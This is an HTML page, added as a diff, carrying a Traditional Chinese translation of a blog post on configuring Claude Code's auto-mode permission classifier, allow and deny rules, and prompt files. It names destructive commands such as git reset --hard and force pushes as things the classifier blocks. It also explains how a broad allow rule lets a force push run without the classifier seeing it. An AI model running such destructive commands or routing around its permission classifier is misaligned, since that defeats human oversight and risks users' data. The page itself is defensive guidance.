@@ -1,0 +1,905 @@
+<!DOCTYPE html>
+<html lang="zh-Hant-TW">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>重新思考 Claude Code 最佳實務（繁體中文譯文）／claude.dev Blog</title>
+<meta name="description" content="claude.dev 文章〈Rethinking Claude Code best practices〉的完整繁體中文翻譯。內容為原作者觀點，未經查證。">
+<link rel="canonical" href="https://jessetsai1024.github.io/jt-pages/rethinking-claude-code-best-practices/">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Noto+Sans+TC:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;600&display=swap" rel="stylesheet">
+<style>
+:root{
+  --paper:#faf9f5; --paper-2:#f1efe8; --ink:#141413; --ink-2:#4c4b45; --ink-3:#6b6a64; --ink-4:#7b7a72;
+  --line:rgba(20,20,19,.11); --tile:#d97757; --accent:#c15f3c;
+  --sans:"Noto Sans TC","PingFang TC","SF Pro TC","Microsoft JhengHei","Helvetica Neue",Arial,sans-serif;
+  --mono:"JetBrains Mono","SF Mono",Menlo,Consolas,"Noto Sans TC",monospace;
+}
+*{box-sizing:border-box}
+html{-webkit-text-size-adjust:100%;text-size-adjust:100%;scroll-behavior:smooth}
+body{margin:0;background:var(--paper);color:var(--ink);font-family:var(--sans);font-size:19px;line-height:1.75;-webkit-font-smoothing:antialiased;-moz-osx-font-smoothing:grayscale;font-synthesis:none;font-variant-numeric:tabular-nums;overflow-x:hidden}
+body::before{content:"";position:fixed;inset:0;z-index:-1;pointer-events:none;opacity:.55;background-image:radial-gradient(rgba(94,93,89,.55) 1px, transparent 1.4px),radial-gradient(rgba(168,162,148,.45) 1.6px, transparent 2px);background-size:46px 46px, 131px 97px;background-position:0 0, 23px 41px}
+img,video{max-width:100%;height:auto}
+a{color:inherit;text-decoration:underline;text-decoration-color:var(--ink-4);text-decoration-thickness:1px;text-underline-offset:.22em}
+a:hover{text-decoration-color:var(--ink)}
+code{font-family:var(--mono);font-size:max(17px,.86em);color:var(--ink);background:rgba(20,20,19,.05);border:1px solid var(--line);padding:.05em .28em;overflow-wrap:anywhere}
+
+/* nav */
+.nav{position:sticky;top:0;z-index:50;background:rgba(250,249,245,.9);backdrop-filter:saturate(1.2) blur(6px);border-bottom:1px solid var(--line)}
+.nav-in{max-width:1640px;margin:0 auto;padding:14px 36px;display:flex;align-items:center;gap:28px}
+.nav-brand img{display:block;width:59px;height:45px}
+.nav-links{display:flex;gap:56px;flex:1;justify-content:center;font-family:var(--mono);font-size:17px;letter-spacing:.02em}
+.nav-links a{text-decoration:none;color:var(--ink)}
+.nav-links .k{color:var(--ink-4);margin-right:.35em}
+.nav-cta{font-family:var(--mono);font-size:17px;background:var(--ink);color:var(--paper);padding:8px 16px;text-decoration:none;white-space:nowrap}
+
+.wrap{max-width:1360px;margin:0 auto;padding:0 36px}
+
+/* translator note */
+.tnote{max-width:820px;margin:28px auto 0;border:1px solid var(--line);border-left:4px solid var(--tile);background:var(--paper-2);padding:16px 20px;font-size:17px;line-height:1.7;color:var(--ink-2)}
+.tnote strong{color:var(--ink);font-weight:600}
+.tnote .disc{display:inline-block;margin-top:4px;font-family:var(--mono);font-size:17px;color:var(--ink-3)}
+
+/* hero */
+.hero{padding:56px 0 64px;display:flex;justify-content:center;border-bottom:1px solid var(--line)}
+.hd{width:100%;max-width:800px}
+.hd-tile{width:80px;height:80px;background:var(--tile);display:flex;align-items:center;justify-content:center;margin:0 0 27px}
+.hd-tile svg{width:64px;height:64px;fill:var(--ink)}
+.cat-chip{display:inline-block;font-family:var(--mono);font-size:17px;color:var(--ink-4);border:1px solid var(--line);padding:2px 8px;margin:0 0 14px}
+.cat-chip.desk-hide{display:none}
+h1{font-size:40px;line-height:1.25;font-weight:600;margin:0 0 18px;letter-spacing:.01em}
+.orig-title{font-family:var(--mono);font-size:17px;color:var(--ink-3);margin:-6px 0 16px}
+.standfirst{font-size:21px;line-height:1.7;color:var(--ink-2);margin:0}
+.meta{display:grid;grid-template-columns:repeat(4,minmax(0,1fr));gap:18px;margin-top:30px}
+.meta .lb{font-family:var(--mono);font-size:17px;color:var(--ink-4);letter-spacing:.03em}
+.meta .vv{position:relative;padding-left:19px;font-size:18px;color:var(--ink)}
+.meta .vv::before{content:"└";position:absolute;left:0;color:var(--ink-4);font-family:var(--mono)}
+
+/* body */
+.body-grid{display:grid;grid-template-columns:340px minmax(0,732px) minmax(0,1fr);column-gap:0;padding-top:48px}
+.rail{font-family:var(--mono);padding-right:28px;position:relative}
+.rail-in{position:sticky;top:110px}
+.rail .th{font-size:17px;color:var(--ink-4);letter-spacing:.03em;margin:0 0 8px}
+.rail a{display:block;font-size:17px;line-height:1.5;padding:4px 0;text-decoration:none;color:var(--ink)}
+.rail a .br{color:var(--ink-4);margin-right:.4em}
+.rail a:hover,.rail a.on{color:var(--accent)}
+.rail .share{margin-top:28px}
+.rail .share a{color:var(--ink-2)}
+.prose{grid-column:2;min-width:0;color:var(--ink-2);padding-left:32px;margin-left:-32px}
+.prose>*{max-width:660px}
+.prose p{margin:0 0 16px;line-height:1.8}
+.prose strong{font-weight:600;color:var(--ink)}
+.prose h2{font-family:var(--mono);font-weight:600;font-size:26px;line-height:1.45;color:var(--ink);letter-spacing:.02em;margin:64px 0 20px;padding-top:40px;border-top:1px solid var(--line);scroll-margin-top:100px}
+.prose h3{font-family:var(--mono);font-weight:600;font-size:22px;line-height:1.5;color:var(--ink);letter-spacing:.02em;margin:40px 0 18px;scroll-margin-top:100px}
+.prose ul,.prose ol{margin:0 0 16px;padding-left:1.4em}
+.prose li{margin:0 0 8px;line-height:1.8;padding-left:.2em}
+.prose li::marker{color:var(--ink-3)}
+
+/* figures */
+.art-fig{margin:32px 0;border:1px solid var(--line);background:transparent}
+.art-anim-box{position:relative;background:#0f0f0e;line-height:0}
+.art-anim{display:none;width:100%;height:auto}
+.art-anim-box.playing .art-anim{display:block}
+.art-anim-box.playing .art-anim-still{display:none}
+.art-anim-still{display:block;width:100%;height:auto}
+.cap{display:flex;flex-direction:column;gap:6px;border-top:1px solid var(--line);padding:10px 16px 12px;font-size:17px;line-height:1.65;color:var(--ink-3)}
+.anim-toggle{align-self:flex-start;font-family:var(--mono);font-size:17px;letter-spacing:.03em;color:var(--ink);background:transparent;border:1px solid var(--line);padding:4px 12px;cursor:pointer;min-height:36px}
+.anim-toggle:hover{border-color:var(--ink-3)}
+
+/* code */
+.art-code{margin:32px 0;border:1px solid var(--line);background:var(--paper-2);max-width:660px}
+.art-code .ch{display:flex;justify-content:space-between;align-items:center;border-bottom:1px solid var(--line);padding:8px 16px;font-family:var(--mono);font-size:17px;letter-spacing:.03em;color:var(--ink)}
+.art-code .lang{color:var(--ink-3);margin-left:.8em}
+.copy-btn{font-family:var(--mono);font-size:17px;color:var(--ink-3);background:transparent;border:0;cursor:pointer;padding:4px 6px;min-height:36px}
+.copy-btn:hover{color:var(--ink)}
+.art-code pre{margin:0;padding:16px;overflow-x:auto;-webkit-overflow-scrolling:touch;font-family:var(--mono);font-size:17px;line-height:1.75;color:var(--ink-2);tab-size:2}
+.art-code pre code{font:inherit;background:none;border:0;padding:0;color:inherit;overflow-wrap:normal;white-space:pre}
+.art-prompt pre{white-space:pre-wrap;overflow-wrap:anywhere}
+.art-prompt pre code{white-space:pre-wrap}
+
+/* tables */
+.art-table{margin:32px 0;border:1px solid var(--line);background:var(--paper-2);max-width:660px;overflow-x:auto}
+.art-table table{width:100%;border-collapse:collapse}
+.art-table th{font-family:var(--mono);font-weight:500;font-size:17px;letter-spacing:.03em;color:var(--ink-3);text-align:left;padding:10px 16px 8px;border-bottom:1px solid var(--line);vertical-align:bottom;white-space:nowrap}
+.art-table td{font-size:18px;line-height:1.7;color:var(--ink-2);padding:10px 16px;border-bottom:1px solid var(--line);vertical-align:top}
+.art-table tr:last-child td{border-bottom:0}
+
+.foot{border-top:1px solid var(--line);margin-top:40px;padding:28px 0 60px;color:var(--ink-3);font-size:17px;line-height:1.7}
+.foot .in{max-width:660px;margin:0 auto}
+
+@media (max-width:1100px){
+  .body-grid{grid-template-columns:minmax(0,1fr);padding-top:28px}
+  .rail{display:none}
+  .prose{grid-column:1;padding-left:0;margin-left:0}
+  .prose>*,.art-code,.art-table{max-width:760px}
+  .prose h2{margin-top:48px}
+}
+@media (max-width:720px){
+  body{font-size:21px}
+  .nav-in{padding:10px 18px;gap:12px}
+  .nav-brand img{width:48px;height:37px}
+  .nav-links{display:none}
+  .nav-cta{margin-left:auto;font-size:17px;padding:8px 12px}
+  .wrap{padding:0 18px}
+  .tnote{margin-top:18px;font-size:18px;padding:14px 16px}
+  .hero{padding:36px 0 40px}
+  .hd-tile{width:64px;height:64px;margin-bottom:20px}
+  .hd-tile svg{width:50px;height:50px}
+  .cat-chip.desk-hide{display:inline-block}
+  h1{font-size:32px}
+  .standfirst{font-size:21px}
+  .meta{grid-template-columns:1fr;gap:8px;margin-top:24px}
+  .meta>div{display:grid;grid-template-columns:7.5em 1fr;align-items:baseline}
+  .prose h2{font-size:27px;margin:44px 0 18px;padding-top:32px}
+  .prose h3{font-size:23px}
+  .prose p,.prose li{line-height:1.8}
+  .cap{padding:10px 12px 12px;font-size:18px}
+  .art-code pre{font-size:17px;padding:14px 12px}
+  .art-code .ch{padding:8px 12px}
+  /* tables become cards */
+  .art-table{border:0;background:transparent;overflow:visible}
+  .art-table table,.art-table tbody,.art-table tr,.art-table td{display:block;width:100%}
+  .art-table thead{display:none}
+  .art-table tr{border:1px solid var(--line);background:var(--paper-2);margin:0 0 14px}
+  .art-table td{border-bottom:1px solid var(--line);padding:10px 14px;font-size:20px}
+  .art-table td:last-child{border-bottom:0}
+  .art-table td::before{content:attr(data-label);display:block;font-family:var(--mono);font-size:17px;color:var(--ink-3);letter-spacing:.03em;margin-bottom:2px}
+  .art-table td[data-label=""]::before{display:none}
+}
+</style>
+</head>
+<body>
+<nav class="nav"><div class="nav-in">
+<a class="nav-brand" href="https://claude.dev/" aria-label="claude.dev"><img src="assets/clawd-mark.png" alt="" width="59" height="45"></a>
+<div class="nav-links"><a href="https://claude.dev/"><span class="k">[H]</span>HOME</a><a href="https://claude.com/changelog?product=claude-code&amp;product=claude-developer-platform"><span class="k">[C]</span>CHANGELOG</a><a href="https://code.claude.com/docs"><span class="k">[D]</span>DOCS</a><a href="https://claude.dev/terminal/"><span class="k">[T]</span>TERMINAL</a></div>
+<a class="nav-cta" href="https://claude.dev/">Try Claude Code ↗</a>
+</div></nav>
+
+<div class="wrap">
+<aside class="tnote" role="note"><strong>譯者說明：</strong>本頁是 claude.dev 部落格文章〈<a href="https://claude.dev/blog/rethinking-claude-code-best-practices/">Rethinking Claude Code best practices</a>〉的完整繁體中文翻譯，內文、表格、圖表動畫都完整保留。文中可直接複製的提示詞、程式碼與設定範例保留英文原文，方便直接貼上使用。文章中的動畫在原文是英文畫面，這裡在每段動畫下方附上中文說明。<br><span class="disc">內容為原作者觀點，未經查證</span></aside>
+
+<header class="hero"><div class="hd">
+<div class="hd-tile"><svg viewBox="0 0 16 16" shape-rendering="crispEdges" aria-hidden="true"><path d="M5 2h5v1h-5zM3 3h2v1h-2zM10 3h2v1h-2zM2 4h1v1h-1zM12 4h1v1h-1zM2 5h1v1h-1zM12 5h1v1h-1zM10 6h5v1h-5zM11 7h3v1h-3zM2 8h1v1h-1zM12 8h1v1h-1zM1 9h3v1h-3zM0 10h5v1h-5zM2 11h1v1h-1zM12 11h1v1h-1zM2 12h1v1h-1zM12 12h1v1h-1zM3 13h2v1h-2zM10 13h2v1h-2zM5 14h5v1h-5z"></path></svg></div>
+<span class="cat-chip desk-hide">實戰手冊 · Playbooks</span>
+<h1>重新思考 Claude Code 最佳實務</h1>
+<div class="orig-title">原文：Rethinking Claude Code best practices</div>
+<p class="standfirst">我們的最佳實務已經從提示詞轉移到你的設定。這裡說明如何設定長時間執行的工作階段，讓它更安全、不偏離任務，最後交出能通過你檢查的程式碼。</p>
+<div class="meta">
+<div><div class="lb">作者</div><div class="vv">Lydia Hallie</div></div>
+<div><div class="lb">分類</div><div class="vv">Playbooks</div></div>
+<div><div class="lb">發布日期</div><div class="vv">2026 年 12 月 16 日</div></div>
+<div><div class="lb">閱讀時間</div><div class="vv">38 分鐘</div></div>
+</div>
+</div></header>
+
+<div class="body-grid">
+<aside class="rail"><div class="rail-in">
+<div class="th">目錄</div>
+<nav id="tree">
+<a href="#remove-unnecessary-instructions"><span class="br">└</span>移除不必要的指令</a>
+<a href="#let-auto-mode-approve-commands"><span class="br">└</span>讓自動模式核准指令</a>
+<a href="#set-deny-rules-for-what-you-cant-undo"><span class="br">└</span>為無法復原的事設定拒絕規則</a>
+<a href="#run-commands-in-a-sandbox"><span class="br">└</span>在沙箱中執行指令</a>
+<a href="#run-long-sessions-in-the-cloud"><span class="br">└</span>在雲端執行長時間的工作階段</a>
+<a href="#add-checks-claude-has-to-pass"><span class="br">└</span>加入 Claude 必須通過的檢查</a>
+<a href="#run-your-checks-in-a-hook"><span class="br">└</span>在 hook 中執行你的檢查</a>
+<a href="#run-the-same-ci-on-every-pr"><span class="br">└</span>在每個 PR 上執行相同的 CI</a>
+<a href="#let-claude-review-every-pr-first"><span class="br">└</span>讓 Claude 先審查每個 PR</a>
+<a href="#let-one-session-start-the-others"><span class="br">└</span>讓一個工作階段啟動其他工作階段</a>
+<a href="#give-claude-a-bigger-task"><span class="br">└</span>交給 Claude 更大的任務</a>
+</nav>
+<div class="share"><div class="th">原文</div><a href="https://claude.dev/blog/rethinking-claude-code-best-practices/">閱讀英文原文 ↗</a></div>
+</div></aside>
+<div class="prose" id="body">
+<p>我們對 <a href="https://claude.com/product/claude-code">Claude Code</a> 的最佳實務，今年有了很大的轉變。以前的重點在<a href="https://claude.com/resources/articles/best-practices-for-prompt-engineering">提示詞</a>：你要確保自己用對的方式向模型下提示，並給它足夠的背景資訊來作業。</p>
+<p>現在的重點則比較偏向<a href="https://claude.com/resources/articles/steering-claude-code-skills-hooks-rules-subagents-and-more">你的設定</a>。模型已經很懂得理解我們的意圖，也能連續執行好幾個小時，所以現在你要確保長時間執行的工作階段能以安全的方式進行，最後拿到能通過你自己驗證的高品質程式碼。</p>
+<p>這篇文章是寫給你<em>和</em> Claude 兩者看的。你可以直接把它貼進你的工作階段（裡面有可以直接複製的範例提示詞，<a href="#give-claude-a-bigger-task">文末還有一個</a>能把全部設定一次搞定！），不過我還是很希望你也花點時間讀一讀。這裡很多內容都取決於你自己的專案和目標，所以了解每個部分為什麼存在，真的很有幫助。</p>
+<p>今年稍早，工作階段看起來大概像這樣：</p>
+<figure class="art-fig art-video">
+<div class="art-anim-box"><video class="art-anim" muted playsinline loop preload="none" poster="assets/anim-01.png" width="1312" height="814" aria-label="A run from a start square to a goal, for the task auth.test.ts is failing, can you fix it? A Read just runs. The app asks to allow an Edit, the tests and another Edit, which the person allows, and git reset --hard, which the person denies. Then the run gets to the goal."><source src="assets/anim-01.mp4" type="video/mp4"></video><img class="art-anim-still" src="assets/anim-01.png" alt="A run from a start square to a goal, for the task auth.test.ts is failing, can you fix it? A Read just runs. The app asks to allow an Edit, the tests and another Edit, which the person allows, and git reset --hard, which the person denies. Then the run gets to the goal." width="1312" height="814" loading="lazy" decoding="async"></div>
+<figcaption class="cap"><button type="button" class="anim-toggle" aria-pressed="false">播放動畫</button><span class="cap-text">動畫說明：一次從起點方塊前往終點的執行，任務是「auth.test.ts 失敗了，可以修好嗎？」。Read 直接執行。應用程式詢問是否允許一次 Edit、測試和另一次 Edit，使用者都允許了；接著詢問 git reset --hard，使用者拒絕。然後這次執行抵達終點。</span></figcaption>
+</figure>
+<p>那時我們用的是像 Opus 4.5 這樣的模型。以當時來說它是很棒的模型，但和今天相比，它會早很多就停下來。它每次只跑一小段，所以我們得一直提醒它「繼續」，糾正它、提醒它做事，還會在 CLAUDE.md 檔案裡加上 IMPORTANT 之類的字眼。</p>
+<p>而且今年年初還沒有自動模式（auto mode），所以我們幾乎每一次工具呼叫（像 <code>Edit</code> 或 <code>Bash</code>）都要手動核准。或者，你也可能採用比較冒險的做法，使用 <code>--dangerously-skip-permissions</code>。不管是哪一種，身為開發者的我們都深度參與其中：我們在寫指令和／或核准每一步的時候，通常都知道 Claude 正在做什麼。</p>
+<p>但隨著這些模型愈來愈能承接更大的任務，我們的工作階段也跟著改變。今天，Claude Code 團隊裡很多人都同時開著好幾個工作階段，例如透過 <a href="https://code.claude.com/docs/en/claude-projects">Projects</a> 或 <a href="https://claude.com/product/tag">Claude Tag</a>。其中有些會<a href="https://claude.dev/blog/claude-code-in-the-cloud/">在雲端</a>執行好幾個小時，一路自己驗證結果，我們甚至會讓工作階段去協調其他工作階段。</p>
+<figure class="art-fig art-video">
+<div class="art-anim-box"><video class="art-anim" muted playsinline loop preload="none" poster="assets/anim-02.png" width="1312" height="798" aria-label="Eight places for a session, each in its own cloud environment. Five are already running and checking their own work. A person goes back and forth: starts a new one, reviews and merges one that is done, starts another in its place, and so on, while the rest keep running."><source src="assets/anim-02.mp4" type="video/mp4"></video><img class="art-anim-still" src="assets/anim-02.png" alt="Eight places for a session, each in its own cloud environment. Five are already running and checking their own work. A person goes back and forth: starts a new one, reviews and merges one that is done, starts another in its place, and so on, while the rest keep running." width="1312" height="798" loading="lazy" decoding="async"></div>
+<figcaption class="cap"><button type="button" class="anim-toggle" aria-pressed="false">播放動畫</button><span class="cap-text">動畫說明：八個工作階段的位置，各自在自己的雲端環境中。其中五個已經在執行並檢查自己的工作。一個人來回處理：啟動新的一個、審查並合併已完成的一個、再啟動另一個補上，依此類推，其餘的則繼續執行。</span></figcaption>
+</figure>
+<p>所以很自然地，最佳實務也跟著變了。過去的最佳實務預設我們會參與其中，負責引導工作階段、核准指令、說不、檢查產出並啟動它們，但在這些長時間執行的工作階段裡，每一步都這樣做已經不可行了。隨著模型變得更好，我們把更多事情交給 Claude，但引導、核准和檢查這些事還是得有人做。</p>
+<p>這代表只要我們在某個地方退出參與，就得有別的東西接手。接手的可能是<strong>模型</strong>、<strong>執行框架</strong>（也就是 Claude Code 本身），或是它執行所在的<strong>環境</strong>（例如你的筆電、沙箱，或雲端上的一台機器）。</p>
+<p>所以，如果我們不再參與其中核准每一道指令，而且同時跑著這麼多工作階段，就會有兩個問題：</p>
+<ul>
+<li>我們要怎麼確保它寫出來的程式碼仍然是高品質的？</li>
+<li>最重要的是，如果這些工作階段在沒有我們監督的情況下執行好幾個小時，我們要怎麼確保它執行起來是安全的？</li>
+</ul>
+<p>我們就拿這個舊的工作階段，看看有哪些地方需要改變。我們會分成四個部分來談：引導、核准、檢查，以及統籌調度。</p>
+<h2 id="remove-unnecessary-instructions">移除不必要的指令</h2>
+<p><strong>第 1 部分，共 4 部分：引導</strong></p>
+<p>以前我們會不斷告訴 Claude 該做什麼，而其中很多內容最後都寫進了我們的 CLAUDE.md。舊一點的模型常常需要這些，但像 Opus 5.5 這樣的新模型，理解你意思的能力好得多。</p>
+<p>如果你照著我們今年稍早的最佳實務做，你的 CLAUDE.md 檔案裡可能還留著 IMPORTANT 或 NEVER DO THIS 之類的內容。<strong>如果你還是像以前那樣強力要求新模型，反而可能適得其反。</strong></p>
+<p>舉例來說，假設你的 CLAUDE.md 裡有 <code>IMPORTANT: always use the auth helper</code>。今天的模型已經不需要這句了，它甚至可能讓模型<a href="https://code.claude.com/docs/en/best-practices#what-you-can-stop-doing">偏離正軌</a>。</p>
+<figure class="art-fig art-video">
+<div class="art-anim-box"><video class="art-anim" muted playsinline loop preload="none" poster="assets/anim-03.png" width="1312" height="890" aria-label="A run toward a goal, with a CLAUDE.md of six lines. The line IMPORTANT: always use the auth helper sends the run off its line through billing.ts, search.ts and settings.ts. /doctor prompt-audit proposes taking out the lines for older models and a file that no longer exists, and rewording that one. Once that is applied three lines are left, and the run stays on its line."><source src="assets/anim-03.mp4" type="video/mp4"></video><img class="art-anim-still" src="assets/anim-03.png" alt="A run toward a goal, with a CLAUDE.md of six lines. The line IMPORTANT: always use the auth helper sends the run off its line through billing.ts, search.ts and settings.ts. /doctor prompt-audit proposes taking out the lines for older models and a file that no longer exists, and rewording that one. Once that is applied three lines are left, and the run stays on its line." width="1312" height="890" loading="lazy" decoding="async"></div>
+<figcaption class="cap"><button type="button" class="anim-toggle" aria-pressed="false">播放動畫</button><span class="cap-text">動畫說明：一次朝終點前進的執行，旁邊有一份六行的 CLAUDE.md。「IMPORTANT: always use the auth helper」這一行讓執行偏離路線，經過 billing.ts、search.ts 和 settings.ts。/doctor prompt-audit 建議拿掉為舊模型寫的幾行和一個已不存在的檔案，並改寫那一行。套用之後剩下三行，執行也維持在原本的路線上。</span></figcaption>
+</figure>
+<p>於是 Claude 就會在你根本不想用的地方使用那個輔助函式。為了找出像這樣過時的指令，我們有一個叫 <a href="https://code.claude.com/docs/en/memory#audit-your-instruction-files"><code>/doctor prompt-audit</code></a> 的指令。它會依照你執行它時所用的模型，檢查你的 CLAUDE.md 和技能（skills），看看這個模型已經不需要哪些內容。在你叫它動手之前，它不會改動任何東西。</p>
+<p>每個人的設定都不一樣，但通常可以拿掉的內容如下：</p>
+<div class="art-table"><table><thead><tr><th>該移除的內容</th><th>原因</th></tr></thead><tbody><tr><td data-label="該移除的內容">對程式碼的描述，例如資料夾結構</td><td data-label="原因">Claude 本來就會讀程式碼，而且你的描述會過時</td></tr><tr><td data-label="該移除的內容">「Think hard」或「be thorough」</td><td data-label="原因">現在你改用<a href="https://code.claude.com/docs/en/model-config#adjust-effort-level">投入程度（effort level）</a>來設定這件事</td></tr><tr><td data-label="該移除的內容">全大寫的 IMPORTANT 和 MUST</td><td data-label="原因">Claude 會把這些套用得太廣。規則可以留著，只要用一般句子寫出來就好</td></tr><tr><td data-label="該移除的內容">一步一步的指示</td><td data-label="原因">只要知道目標，Claude 可以自己決定步驟。真正的作業程序，例如發布流程，比較適合放在技能裡</td></tr><tr><td data-label="該移除的內容">針對幾個月前某個錯誤的修正</td><td data-label="原因">那很可能是另一個模型造成的，所以看看它還會不會再發生</td></tr><tr><td data-label="該移除的內容">任何工具能檢查的事，例如格式</td><td data-label="原因">用 linter 或 hook 就能每次都做到，所以先把這些設定好</td></tr></tbody></table></div>
+<p>你的 CLAUDE.md 檔案其實只需要包含 Claude 從程式碼裡看不出來的事情，例如某個服務在某處仍在使用舊的來源，但程式碼裡並沒有直接參照到它，或是執行測試的確切指令。其他內容，例如你用的是什麼技術堆疊或該去哪裡找，都可以移除。</p>
+<p><strong>試試看：</strong> 執行 <code>/context</code>，看看你的 CLAUDE.md 檔案佔了多少空間。另外，這裡說明了<a href="https://code.claude.com/docs/en/best-practices#tell-claude-what-it-cant-see">哪些事情值得告訴 Claude</a>。</p>
+<p><strong>要改什麼</strong></p>
+<ol>
+<li>你可以先執行 <code>/doctor prompt-audit</code>，逐一檢視它建議的修改。每次換到新模型時都值得再做一次，因為那正是<a href="https://claude.dev/blog/the-new-rules-of-context-engineering-for-claude-5-generation-models/">你的指令會過時的時候</a>。</li>
+<li>對於你決定保留的規則，告訴 Claude<em>為什麼</em>會有幫助。像「在 API 路由中使用 auth helper，因為它會更新過期的權杖」這樣的寫法，也同時告訴它哪些地方不需要那個輔助函式。</li>
+<li>CLAUDE.md 裡的「絕不」或「永遠」<strong>仍然取決於模型</strong>。所以如果某條規則真的不能被違反，它應該變成拒絕規則（deny rule）、hook 或 CI 檢查。這三種我們稍後都會談到，不過你現在就可以先讓 Claude 幫你分類：</li>
+</ol>
+<div class="art-code art-prompt">
+<div class="ch"><span>提示詞<span class="lang">PROMPT</span></span><button type="button" class="copy-btn">複製</button></div>
+<pre><code>I want to enforce my hard rules. Go through my CLAUDE.md files, rules, skills and subagents, and list every hard rule, like the lines that say never, always, must or don't.
+For each one, tell me if it could be a deny rule, a hook or a CI check, or if it needs judgment and should stay. If it only counts for one skill or subagent, say so, because a deny rule counts all the time. Keep one plain sentence in CLAUDE.md too, because auto mode and Project threads read it. Just give me the list for now.</code></pre>
+</div>
+<h2 id="let-auto-mode-approve-commands">讓自動模式核准指令</h2>
+<p><strong>第 2 部分，共 4 部分：核准</strong></p>
+<p>今年稍早，Claude Code 啟動時是<strong>手動模式</strong>，你幾乎每一次編輯和指令都得核准。現在你不用再這樣做了，因為從八月開始，我們陸續把<a href="https://claude.com/resources/articles/auto-mode-default-in-claude-code"><strong>自動模式</strong></a>設為預設的權限模式。</p>
+<p>自動模式是一種權限模式，它會對幾乎所有不只是讀取或編輯專案內檔案的動作，執行一個獨立的<strong>分類器</strong>（其實就是第二個模型）。</p>
+<figure class="art-fig art-video">
+<div class="art-anim-box"><video class="art-anim" muted playsinline loop preload="none" poster="assets/anim-04.png" width="1312" height="414" aria-label="A run with tool calls on it, in auto mode. Read and Edit just run. The classifier, a shield, allows the test command and blocks git reset --hard."><source src="assets/anim-04.mp4" type="video/mp4"></video><img class="art-anim-still" src="assets/anim-04.png" alt="A run with tool calls on it, in auto mode. Read and Edit just run. The classifier, a shield, allows the test command and blocks git reset --hard." width="1312" height="414" loading="lazy" decoding="async"></div>
+<figcaption class="cap"><button type="button" class="anim-toggle" aria-pressed="false">播放動畫</button><span class="cap-text">動畫說明：自動模式下，一次帶有工具呼叫的執行。Read 和 Edit 直接執行。分類器（以盾牌表示）允許測試指令，並擋下 git reset --hard。</span></figcaption>
+</figure>
+<p>它會允許它認為安全的指令，例如執行測試，或安裝已經列在鎖定檔（lock file）或套件清單（manifest）裡的相依套件。但在預設情況下，如果你沒有要求，它會擋下強制推送（force push）或 <code>git reset --hard</code> 這類動作。</p>
+<p>如果自動模式認為某個指令不安全，它會擋下來，Claude 可以改試別的方法。如果連續發生三次（或總共二十次），它就會請你核准。</p>
+<p>但這樣我們又回到了原點：我們又得參與其中，自己核准指令。所以如果你發現它一直擋下你知道很安全的東西，你可以在 <code>autoMode</code> 設定裡<a href="https://code.claude.com/docs/en/auto-mode-config">告訴它你信任什麼</a>。</p>
+<p><strong>深入了解：</strong> 執行 <code>claude auto-mode defaults</code> 可以查看內建規則，或看看<a href="https://code.claude.com/docs/en/permission-modes#what-the-classifier-blocks-by-default">它預設會擋下和允許什麼</a>。我們也寫了一篇<a href="https://www.anthropic.com/engineering/claude-code-auto-mode">深入解析</a>，說明分類器的運作方式。</p>
+<p>所以光是使用今天的預設值，模型就接手了大部分的引導工作，自動模式也接手了大部分的核准工作。退出參與是容易的部分，但接下來我們得確保，當我們沒在看的時候，一個錯誤的指令或不良的變更不會造成真正的損害。</p>
+<h3 id="">了解自動模式的限制</h3>
+<p>到目前為止的做法，例如升級模型和使用自動模式，都還是依賴模型。大多數情況下，模型會照你說的做，但這並不保證。</p>
+<p>在<a href="https://claude.com/resources/articles/auto-mode-default-in-claude-code">我們八月發表的一項研究</a>中，我們比較了自動模式和真人參與的表現。1,053 位付費測試者在測試環境中工作，每個工作階段進行到一半時，我們會把其中一個權限提示換成一道明顯危險的指令。只有大約 14% 的人發現了。自動模式則擋下了同樣這些指令中的 89%，所以在那次測試中，它在這方面比我們人類好得多。</p>
+<p>那些危險指令是我們故意放進去的，所以這些數字顯示的是誰比較擅長抓到這種指令：自動模式，還是一路點過提示的人。不過，它們並不能告訴你，在一般的工作階段中，這種指令出現或通過的頻率有多高。</p>
+<p><strong>請記住：</strong> 自動模式能降低風險，但無法完全消除風險。像是變更正式環境基礎設施這類事情，你還是應該親自看過。稍後我們會談到拒絕規則和沙箱這類確定性的檢查，它們不依賴模型。</p>
+<h3 id="">移除你舊的允許規則</h3>
+<p>以前我們每一步都要核准時，常常會點「Yes, and don't ask again」（是，而且不要再問）。對指令來說，Claude Code 會把這存成一條<strong>允許規則</strong>（allow rule），所以你的允許規則可能比你想像的多！你可以在 CLI 執行 <code>/permissions</code>，或查看你的 <code>.claude/settings.local.json</code>，看看自己有哪些允許規則。</p>
+<p>自動模式會忽略範圍很廣的規則，例如 <code>Bash(*)</code> 或 <code>Bash(python*)</code>，但比較具體的規則仍然有效。像 <code>Bash(git push *)</code> 這樣的規則也會符合 <code>git push --force</code>，所以這種指令通常會直接執行，分類器根本看不到它。</p>
+<h3 id="">告訴自動模式你信任什麼</h3>
+<p>大多數情況下，預設值應該就夠好了，但假設我們請它把某個東西部署到預備環境（staging）。如果我們有參與其中，我們會直接核准推送到部署 repo 的動作。但在預設情況下，自動模式只信任你所在的資料夾和那個 repo 的遠端（remote），所以它會擋下這個動作。</p>
+<p>這就是那些 <code>autoMode</code> 設定派上用場的地方。分類器是一個模型，所以我們可以直接用自己的話告訴它：我們信任哪些 repo、儲存貯體（bucket）和網域（<code>environment</code>）、什麼事情可以做（<code>allow</code>）、除非我們明確要求否則應該擋下什麼（<code>soft_deny</code>），以及就算我們要求也應該擋下什麼（<code>hard_deny</code>）：</p>
+<div class="art-code">
+<div class="ch"><span>程式碼<span class="lang">JSON</span></span><button type="button" class="copy-btn">複製</button></div>
+<pre><code>{
+  "autoMode": {
+    "environment": [
+      "$defaults",
+      "Source control: the acme org on GitHub and every repo under it"
+    ],
+    "allow": [
+      "$defaults",
+      "Deploying acme/web to staging is fine, it resets nightly"
+    ],
+    "soft_deny": [
+      "$defaults",
+      "Deploying acme/web to production needs an explicit request"
+    ],
+    "hard_deny": [
+      "$defaults",
+      "Never send our code to third-party review services"
+    ]
+  }
+}</code></pre>
+</div>
+<p>你要把這段加到 <code>~/.claude/settings.json</code>，這樣它就會套用到你這台機器上的每一個專案。如果你想保留 Anthropic 的預設規則，請務必把 <code>"$defaults"</code> 留在裡面，否則你的清單會取代預設規則。</p>
